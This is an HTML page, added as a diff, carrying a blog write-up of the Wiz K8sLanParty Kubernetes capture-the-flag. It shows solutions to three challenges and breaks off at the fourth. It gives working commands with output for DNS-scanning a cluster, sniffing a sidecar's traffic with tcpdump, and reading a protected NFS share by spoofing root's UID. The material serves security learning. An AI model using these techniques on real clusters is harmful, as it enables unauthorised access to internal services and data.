@@ -1,0 +1,1080 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+    <head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width, initial-scale=1'><meta name='description' content="\n1. Recon\nDNSing with the stars You have shell access to compromised a Kubernetes pod at the bottom of this page, and your next objective is to compromise other internal services further. As a warmup, utilize DNS scanning to uncover hidden internal services and obtain the flag. We have &ldquo;loaded your machine with dnscan to ease this process for further challenges.\n">
+<title>K8sLanParty writeup</title>
+
+
+<link rel="canonical" href="http://localhost:1313/p/k8slanparty-writeup/">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="preload" as="style" href="https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&display=swap">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&display=swap">
+
+
+<link rel="stylesheet" href="/scss/style.min.a30a31826a8a3d163dcc46b9d84fc9bb2e8d7c19539facda97c682c0fcc120a6.css"><meta property='og:title' content="K8sLanParty writeup">
+<meta property='og:description' content="\n1. Recon\nDNSing with the stars You have shell access to compromised a Kubernetes pod at the bottom of this page, and your next objective is to compromise other internal services further. As a warmup, utilize DNS scanning to uncover hidden internal services and obtain the flag. We have &ldquo;loaded your machine with dnscan to ease this process for further challenges.\n">
+<meta property='og:url' content='http://localhost:1313/p/k8slanparty-writeup/'>
+<meta property='og:site_name' content='Milad&#39;s blog'>
+<meta property='og:type' content='article'><meta property='article:section' content='Post' /><meta property='article:tag' content='ctf' /><meta property='article:tag' content='kubernetes' /><meta property='article:tag' content='wiz' /><meta property='article:published_time' content='2024-03-21T00:00:00&#43;00:00'/><meta property='article:modified_time' content='2024-03-21T00:00:00&#43;00:00'/>
+<meta name="twitter:title" content="K8sLanParty writeup">
+<meta name="twitter:description" content="\n1. Recon\nDNSing with the stars You have shell access to compromised a Kubernetes pod at the bottom of this page, and your next objective is to compromise other internal services further. As a warmup, utilize DNS scanning to uncover hidden internal services and obtain the flag. We have &ldquo;loaded your machine with dnscan to ease this process for further challenges.\n">
+    <link rel="shortcut icon" href="/favicon.png" />
+
+    </head>
+    <body class="
+    article-page
+    ">
+    <script>
+        (function() {
+            const colorSchemeKey = 'StackColorScheme';
+            if(!localStorage.getItem(colorSchemeKey)){
+                localStorage.setItem(colorSchemeKey, "auto");
+            }
+        })();
+    </script><script>
+    (function() {
+        const colorSchemeKey = 'StackColorScheme';
+        const colorSchemeItem = localStorage.getItem(colorSchemeKey);
+        const supportDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches === true;
+
+        if (colorSchemeItem == 'dark' || colorSchemeItem === 'auto' && supportDarkMode) {
+            
+
+            document.documentElement.dataset.scheme = 'dark';
+        } else {
+            document.documentElement.dataset.scheme = 'light';
+        }
+    })();
+</script>
+<div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky compact">
+    <button class="hamburger hamburger--spin" type="button" id="toggle-menu" aria-label="Toggle Menu">
+        <span class="hamburger-box">
+            <span class="hamburger-inner"></span>
+        </span>
+    </button>
+
+    <header>
+        <figure class="site-avatar">
+                <a href="/">
+                    <img src="/img/avatar.png" 
+                        width="256"
+                        height="256"
+                        class="site-logo"
+                        loading="lazy"
+                        alt="Avatar">
+                </a>
+                
+            </figure>
+        
+        
+        <div class="site-meta">
+            <h1 class="site-name"><a href="/">Milad&#39;s blog</a></h1>
+            <h2 class="site-description">My analyses, notes and writings on information security</h2>
+        </div>
+    </header><ol class="menu-social">
+            
+                <li>
+                    <a 
+                        href='https://github.com/Miladbr'
+                        
+                        title="GitHub"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M9 19c-4.3 1.4 -4.3 -2.5 -6 -3m12 5v-3.5c0 -1 .1 -1.4 -.5 -2c2.8 -.3 5.5 -1.4 5.5 -6a4.6 4.6 0 0 0 -1.3 -3.2a4.2 4.2 0 0 0 -.1 -3.2s-1.1 -.3 -3.5 1.3a12.3 12.3 0 0 0 -6.2 0c-2.4 -1.6 -3.5 -1.3 -3.5 -1.3a4.2 4.2 0 0 0 -.1 3.2a4.6 4.6 0 0 0 -1.3 3.2c0 4.6 2.7 5.7 5.5 6c-.6 .6 -.6 1.2 -.5 2v3.5" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+                <li>
+                    <a 
+                        href='https://linkedin.com/in/miladbr/'
+                        
+                        title="LinkedIn"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-linkedin" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <rect x="4" y="4" width="16" height="16" rx="2"/>
+  <path d="M8 11v5"/>
+  <path d="M8 8h.01"/>
+  <path d="M16 16v-3a2 2 0 0 0 -4 0v3"/>
+</svg>
+
+
+                        
+                    </a>
+                </li>
+            
+                <li>
+                    <a 
+                        href='https://x.com/milad_bahari'
+                        
+                        title="Twitter"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-twitter" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M22 4.01c-1 .49 -1.98 .689 -3 .99c-1.121 -1.265 -2.783 -1.335 -4.38 -.737s-2.643 2.06 -2.62 3.737v1c-3.245 .083 -6.135 -1.395 -8 -4c0 0 -4.182 7.433 4 11c-1.872 1.247 -3.739 2.088 -6 2c3.308 1.803 6.913 2.423 10.034 1.517c3.58 -1.04 6.522 -3.723 7.651 -7.742a13.84 13.84 0 0 0 .497 -3.753c-.002 -.249 1.51 -2.772 1.818 -4.013z" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+        </ol><ol class="menu" id="main-menu">
+        
+        
+        
+        <li >
+            <a href='/' >
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <polyline points="5 12 3 12 12 3 21 12 19 12" />
+  <path d="M5 12v7a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-7" />
+  <path d="M9 21v-6a2 2 0 0 1 2 -2h2a2 2 0 0 1 2 2v6" />
+</svg>
+
+
+
+                
+                <span>Home</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/archives/' >
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-archive" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <rect x="3" y="4" width="18" height="4" rx="2" />
+  <path d="M5 8v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-10" />
+  <line x1="10" y1="12" x2="14" y2="12" />
+</svg>
+
+
+
+                
+                <span>Archives</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/search/' >
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-search" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="10" cy="10" r="7" />
+  <line x1="21" y1="21" x2="15" y2="15" />
+</svg>
+
+
+
+                
+                <span>Search</span>
+            </a>
+        </li>
+        
+        <li class="menu-bottom-section">
+            <ol class="menu">
+
+                
+                    <li id="dark-mode-toggle">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="8" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="16" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <span>Dark Mode</span>
+                    </li>
+                
+            </ol>
+        </li>
+    </ol>
+</aside>
+
+    
+
+            <main class="main full-width">
+    <article class="main-article">
+    <header class="article-header">
+
+    <div class="article-details">
+    
+    <header class="article-category">
+        
+            
+            
+            
+            <a href="/categories/ctf/" style="background-color: hsl(332, 60%, 84%); color: hsl(332, 60%, 15%);">
+                Ctf
+            </a>
+        
+            
+            
+            
+            <a href="/categories/kubernetes/" style="background-color: hsl(109, 60%, 84%); color: hsl(109, 60%, 15%);">
+                Kubernetes
+            </a>
+        
+            
+            
+            
+            <a href="/categories/wiz/" style="background-color: hsl(237, 60%, 84%); color: hsl(237, 60%, 15%);">
+                Wiz
+            </a>
+        
+    </header>
+    
+
+    <div class="article-title-wrapper">
+        <h2 class="article-title">
+            <a href="/p/k8slanparty-writeup/">K8sLanParty writeup</a>
+        </h2>
+    
+        
+    </div>
+
+    
+    
+    
+    
+    
+    
+    
+    <footer class="article-meta">
+        
+            <div class="inline-meta">
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M11.795 21h-6.795a2 2 0 0 1 -2 -2v-12a2 2 0 0 1 2 -2h12a2 2 0 0 1 2 2v4" />
+  <circle cx="18" cy="18" r="4" />
+  <path d="M15 3v4" />
+  <path d="M7 3v4" />
+  <path d="M3 11h16" />
+  <path d="M18 16.496v1.504l1 1" />
+</svg>
+                    <time class="article-time--published" datetime='2024-03-21T00:00:00Z'>Mar 21, 2024</time>
+                
+
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-clock" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <polyline points="12 7 12 12 15 15" />
+</svg>
+
+
+
+                    <time class="article-time--reading">
+                        8 minutes read
+                    </time>
+                
+            </div>
+        
+
+        
+
+        
+    </footer>
+    
+</div>
+
+</header>
+
+    
+
+    <section class="article-content">
+    
+    
+    <p><strong><a class="link" href="https://k8slanparty.com/build/assets/logo-159a0fec.png"  target="_blank" rel="noopener"
+    ><img class="gallery-image" data-flex-basis="351px" data-flex-grow="146" height="1324" loading="lazy" sizes="(max-width: 767px) calc(100vw - 30px), (max-width: 1023px) 700px, (max-width: 1279px) 950px, 1232px" src="/p/k8slanparty-writeup/img-1.png" srcset="/p/k8slanparty-writeup/img-1_hu_e1bd181d08c10f74.png 800w, /p/k8slanparty-writeup/img-1_hu_642d4162e21e7c2.png 1600w, /p/k8slanparty-writeup/img-1.png 1941w" width="1941"></a></strong></p>
+<p><strong>1. <a class="link" href="https://k8slanparty.com/challenge/1"  target="_blank" rel="noopener"
+    >Recon</a></strong></p>
+
+    <blockquote>
+        <p>DNSing with the stars
+You have shell access to compromised a Kubernetes pod at the bottom of this page, and your next objective is to compromise other internal services further. As a warmup, utilize DNS scanning to uncover hidden internal services and obtain the flag. We have &ldquo;loaded your machine with dnscan to ease this process for further challenges.</p>
+
+    </blockquote>
+<p>According to the challenge description, we should conduct DNS scanning to locate a svc (service). Sending an HTTP request to this svc may reveal the flag. Initially, we need to determine the IP range, which can be achieved by reading the environment variables. The tool required for DNS scanning is located within a container. After executing the dnscan binary against the IP range <code>10.100.*.*</code>, we discovered a svc. Subsequently, sending an HTTP request to this svc provided us with the flag.</p>
+<p><strong>- Find IP range:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="hl"><span class="lnt">15
+</span></span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ env
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_SERVICE_PORT_HTTPS</span><span class="o">=</span><span class="m">443</span>
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_SERVICE_PORT</span><span class="o">=</span><span class="m">443</span>
+</span></span><span class="line"><span class="cl"><span class="nv">USER_ID</span><span class="o">=</span>fc3c21f6-5d0d-4474-8e22-4d77727141e8
+</span></span><span class="line"><span class="cl"><span class="nv">HISTSIZE</span><span class="o">=</span><span class="m">2048</span>
+</span></span><span class="line"><span class="cl"><span class="nv">PWD</span><span class="o">=</span>/home/player
+</span></span><span class="line"><span class="cl"><span class="nv">HOME</span><span class="o">=</span>/home/player
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_PORT_443_TCP</span><span class="o">=</span>tcp://10.100.0.1:443
+</span></span><span class="line"><span class="cl"><span class="nv">HISTFILE</span><span class="o">=</span>/home/player/.bash_history
+</span></span><span class="line"><span class="cl"><span class="nv">TMPDIR</span><span class="o">=</span>/tmp
+</span></span><span class="line"><span class="cl"><span class="nv">TERM</span><span class="o">=</span>xterm-256color
+</span></span><span class="line"><span class="cl"><span class="nv">SHLVL</span><span class="o">=</span><span class="m">1</span>
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_PORT_443_TCP_PROTO</span><span class="o">=</span>tcp
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_PORT_443_TCP_ADDR</span><span class="o">=</span>10.100.0.1
+</span></span><span class="line hl"><span class="cl"><span class="nv">KUBERNETES_SERVICE_HOST</span><span class="o">=</span>10.100.0.1
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_PORT</span><span class="o">=</span>tcp://10.100.0.1:443
+</span></span><span class="line"><span class="cl"><span class="nv">KUBERNETES_PORT_443_TCP_PORT</span><span class="o">=</span><span class="m">443</span>
+</span></span><span class="line"><span class="cl"><span class="nv">HISTFILESIZE</span><span class="o">=</span><span class="m">2048</span>
+</span></span><span class="line"><span class="cl"><span class="nv">_</span><span class="o">=</span>/usr/bin/env
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Scan IP range:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="hl"><span class="lnt">5
+</span></span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ dnscan -subnet 10.100.*.*
+</span></span><span class="line"><span class="cl"><span class="m">34996</span> / <span class="m">65536</span> <span class="o">[</span>-----------------------------------------------------------------&gt;_________________________________________________________<span class="o">]</span> 
+</span></span><span class="line"><span class="cl">53.40% <span class="m">978</span> p/s10.100.136.254 getflag-service.k8s-lan-party.svc.cluster.local.
+</span></span><span class="line"><span class="cl"><span class="m">65476</span> / <span class="m">65536</span> <span class="o">[</span>--------------------------------------------------------------------------------------------------------------------------&gt;<span class="o">]</span> 
+</span></span><span class="line hl"><span class="cl">99.91% <span class="m">977</span> p/s10.100.136.254 -&gt; getflag-service.k8s-lan-party.svc.cluster.local.
+</span></span><span class="line"><span class="cl"><span class="m">65536</span> / <span class="m">65536</span> <span class="o">[</span>--------------------------------------------------------------------------------------------------------------------------<span class="o">]</span> 100.00% <span class="m">980</span> p/s
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Send HTTP request to service:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="hl"><span class="lnt">2
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ curl getflag-service.k8s-lan-party.svc.cluster.local
+</span></span><span class="line hl"><span class="cl">wiz_k8s_lan_party<span class="o">{</span>between-thousands-of-ips-you-found-your-northen-star<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>2. <a class="link" href="https://k8slanparty.com/challenge/2"  target="_blank" rel="noopener"
+    >Finding Neighbours</a></strong></p>
+
+    <blockquote>
+        <p>Hello?
+Sometimes, it seems we are the only ones around, but we should always be on guard against invisible sidecars reporting sensitive secrets.</p>
+
+    </blockquote>
+<p>All the challenges in this CTF revolve around network misconfigurations, so this one should somehow relate to the topic. Initially, I ran a DNS scan and discovered a svc, but sending HTTP requests to the service didn&rsquo;t lead me to the flag. The challenge description mentioned a sidecar, indicating a shared network namespace. Additionally, the hint provided by the challenge logo pointed towards sniffing. Upon examining the open network connections, this idea was supported. Utilizing tcpdump to capture network traffic ultimately led us to uncover the flag.</p>
+<p><strong>- Scan IP range:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="hl"><span class="lnt">5
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ dnscan -subnet 10.100.*.*
+</span></span><span class="line"><span class="cl"><span class="m">43753</span> / <span class="m">65536</span> <span class="o">[</span>----------------------------------------------------------------------------------&gt;________________________________________<span class="o">]</span> 66.76% <span class="m">967</span> p/s
+</span></span><span class="line"><span class="cl">10.100.171.123 reporting-service.k8s-lan-party.svc.cluster.local.
+</span></span><span class="line"><span class="cl"><span class="m">65405</span> / <span class="m">65536</span> <span class="o">[</span>--------------------------------------------------------------------------------------------------------------------------&gt;<span class="o">]</span> 99.80% <span class="m">967</span> p/s10.100.171.123 -&gt; 
+</span></span><span class="line hl"><span class="cl">reporting-service.k8s-lan-party.svc.cluster.local.
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Get open connection:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ netstat -tnluap
+</span></span><span class="line"><span class="cl">Active Internet connections <span class="o">(</span>servers and established<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:44070     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:40752     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:41876     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:46492     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:46494     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:41872     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:34570     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:34580     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:40740     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:59264     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:59276     10.100.171.123:80       TIME_WAIT   -                   
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 192.168.4.203:44066     10.100.171.123:80       TIME_WAIT   -  
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Capture traffic:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="hl"><span class="lnt">5
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ tcpdump -A -i any dst host 10.100.171.123 <span class="p">|</span> grep <span class="s2">&#34;wiz_k8s&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">tcpdump: verbose output suppressed, use -v<span class="o">[</span>v<span class="o">]</span>... <span class="k">for</span> full protocol decode
+</span></span><span class="line"><span class="cl">listening on any, link-type LINUX_SLL2 <span class="o">(</span>Linux cooked v2<span class="o">)</span>, snapshot length <span class="m">262144</span> bytes
+</span></span><span class="line hl"><span class="cl">wiz_k8s_lan_party<span class="o">{</span>good-crime-comes-with-a-partner-in-a-sidecar<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>3. <a class="link" href="https://k8slanparty.com/challenge/3"  target="_blank" rel="noopener"
+    >Data Leakage</a></strong></p>
+
+    <blockquote>
+        <p>Exposed File Share<br>
+The targeted big corp utilizes outdated, yet cloud-supported technology for data storage in production. But oh my, this technology was introduced in an era when access control was only network-based 🤦‍️.</p>
+
+    </blockquote>
+<p>This challenge was easy to solve, yet I encountered some difficulty to find a start point :D. It took me a while to comprehend what was clearly ponited out, NETWORK STORAGE! Upon inspecting the mount information it is apparent that the flag resides within <code>flag.txt</code> in the <code>/efs</code> directory, However we lack permission to access the content due to UID mapping. As observed in the mount information this is an <a class="link" href="https://docs.aws.amazon.com/efs/latest/ug/accessing-fs-nfs-permissions.html#accessing-fs-nfs-permissions-ex-scenarios"  target="_blank" rel="noopener"
+    >EFS share</a>. By manipulating the UID and GID, we can access the file content. However, the capabilities within this container are limited, preventing us from remounting or remapping the user ID through the creation of another namespace. Alternatively, we can communicate directly with the NFS server and modify our UID and GID using the <code>nfs-cat</code> and <code>nfs-ls</code> binaries.</p>
+<p><strong>- Check mount:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="hl"><span class="lnt"> 2
+</span></span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ mount <span class="p">|</span> grep nfs
+</span></span><span class="line hl"><span class="cl">fs-0779524599b7d5e7e.efs.us-west-1.amazonaws.com:/ on /efs <span class="nb">type</span> nfs4
+</span></span><span class="line"><span class="cl"><span class="o">(</span>ro,relatime,vers<span class="o">=</span>4.1,rsize<span class="o">=</span>1048576,wsize<span class="o">=</span>1048576,namlen<span class="o">=</span>255,hard,noresvport,
+</span></span><span class="line"><span class="cl"><span class="nv">proto</span><span class="o">=</span>tcp,timeo<span class="o">=</span>600,retrans<span class="o">=</span>2,sec<span class="o">=</span>sys,clientaddr<span class="o">=</span>192.168.4.189,
+</span></span><span class="line"><span class="cl"><span class="nv">local_lock</span><span class="o">=</span>none,addr<span class="o">=</span>192.168.124.98<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ ls -lah /efs
+</span></span><span class="line"><span class="cl">total 8.0K
+</span></span><span class="line"><span class="cl">drwxr-xr-x <span class="m">2</span> root   root   6.0K Mar <span class="m">11</span> 11:43 .
+</span></span><span class="line"><span class="cl">drwxr-xr-x <span class="m">1</span> player player   <span class="m">51</span> Mar <span class="m">19</span> 09:03 ..
+</span></span><span class="line"><span class="cl">---------- <span class="m">1</span> daemon daemon   <span class="m">73</span> Mar <span class="m">11</span> 13:52 flag.txt
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">player@wiz-k8s-lan-party:/efs$ cat flag.txt
+</span></span><span class="line"><span class="cl">cat: flag.txt: Permission denied
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Change uid and gid:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="hl"><span class="lnt">1
+</span></span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="hl"><span class="lnt">5
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line hl"><span class="cl">player@wiz-k8s-lan-party:~$ nfs-ls <span class="s2">&#34;nfs://192.168.124.98/?uid=0&amp;gid=0&amp;version=4&#34;</span>
+</span></span><span class="line"><span class="cl">----------  <span class="m">1</span>   <span class="m">1</span>   <span class="m">1</span>           <span class="m">73</span> flag.txt
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ nfs-cat <span class="s2">&#34;nfs://192.168.124.98//flag.txt?uid=0&amp;gid=0&amp;version=4&#34;</span>
+</span></span><span class="line hl"><span class="cl">wiz_k8s_lan_party<span class="o">{</span>old-school-network-file-shares-infiltrated-the-cloud!<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>4. <a class="link" href="https://k8slanparty.com/challenge/4"  target="_blank" rel="noopener"
+    >Bypassing Boundaries</a></strong></p>
+
+    <blockquote>
+        <p>The Beauty and The Ist
+Apparently, new service mesh technologies hold unique appeal for ultra-elite users (root users). Don&rsquo;t abuse this power; use it responsibly and with caution.</p>
+
+    </blockquote>
+<p><strong>AuthorizationPolicy:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-yaml" data-lang="yaml"><span class="line"><span class="cl"><span class="nt">apiVersion</span><span class="p">:</span><span class="w"> </span><span class="l">security.istio.io/v1beta1</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="nt">kind</span><span class="p">:</span><span class="w"> </span><span class="l">AuthorizationPolicy</span><span class="w">
